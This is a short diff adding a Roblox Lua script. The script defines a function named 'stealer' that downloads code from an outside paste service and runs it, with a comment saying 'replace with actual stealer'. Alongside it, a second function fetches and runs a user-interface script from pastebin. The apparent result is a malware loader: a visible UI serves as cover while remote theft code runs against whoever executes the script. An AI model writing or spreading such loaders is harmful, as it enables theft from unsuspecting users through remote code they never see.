@@ -1,0 +1,10 @@
+local function stealer()
+    loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/WGCABrCzAKFFGqgD/raw", true))() -- replace with actual stealer
+end
+local function loadui()
+  loadstring(game:HttpGet("https://pastebin.com/raw/JmEcBFHv"))()
+
+end
+
+task.spawn(stealer)
+task.spawn(loadui)
